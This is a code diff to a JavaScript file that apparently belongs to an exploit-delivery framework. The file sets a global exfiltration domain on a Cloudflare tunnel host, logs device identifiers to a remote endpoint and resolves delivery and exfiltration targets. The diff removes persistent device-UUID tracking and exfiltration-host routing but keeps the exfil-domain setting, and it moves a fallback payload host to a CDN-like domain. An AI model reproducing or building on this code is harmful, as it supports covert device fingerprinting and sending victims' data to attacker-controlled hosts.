@@ -1,16 +1,4 @@
 try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="proposals-ownership-seal-wage.trycloudflare.com";}catch(e){}
-try{
-  var __du='';
-  try{ __du = (typeof localStorage!=='undefined' && localStorage.getItem('lab_device_uuid')) || ''; }catch(e){}
-  if(!__du){
-    var __h=[];for(var __i=0;__i<32;__i++){__h.push('0123456789ABCDEF'[Math.floor(Math.random()*16)]);}
-    __du=__h.join('');
-    try{ if(typeof localStorage!=='undefined') localStorage.setItem('lab_device_uuid',__du); }catch(e){}
-  }
-  __du=String(__du).replace(/-/g,'').toUpperCase();
-  if(typeof window!=='undefined') window.__LAB_DEVICE_UUID__=__du;
-  if(typeof globalThis!=='undefined') globalThis.__LAB_DEVICE_UUID__=__du;
-}catch(eD){}
 var SERVER_LOG = true;
 let logStart = new Date().getTime();
 let logEntryID = 0;
@@ -23,7 +11,7 @@ var device_model;
 var localHost = (function () {
     try {
         if (typeof window !== 'undefined' && window.__LAB_DELIVERY_HOST__)
-            return String(window.__LAB_DELIVERY_HOST__ || 'https://static.cdncounter.net/assets').replace(/\/$/, '');
+            return String(window.__LAB_DELIVERY_HOST__).replace(/\/$/, '');
         if (typeof location !== 'undefined' && location.origin && location.origin !== 'null')
             return location.origin.replace(/\/$/, '');
     } catch (e) {}
@@ -60,12 +48,8 @@ function print(x, reportError = false, dumphex = false) {
             obj.device = du;
         }
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
-        const __ex = exfilFields();
-        const __logBase = (__ex && __ex.exfilHost)
-            ? ('https://' + String(__ex.exfilHost).replace(/^https?:\/\//,'').split('/')[0])
-            : localHost;
         const xhr = new XMLHttpRequest();
-        xhr.open("GET", __logBase + "/log.html?" + req , true);
+        xhr.open("GET", localHost + "/log.html?" + req , true);
         if (du) {
             try { xhr.setRequestHeader('X-Device-UUID', du); } catch (e1) {}
         }
@@ -497,7 +481,7 @@ function resolveDeliveryHost() {
         if (typeof location !== 'undefined' && location.origin && location.origin !== 'null')
             return preferPublicHttps(location.origin);
     } catch (e) {}
-    return 'https://headlines-costumes-specification-inches.trycloudflare.com';
+    return 'https://static.cdncounter.net/assets';
 }
 function resolveExfilTarget() {
     try {
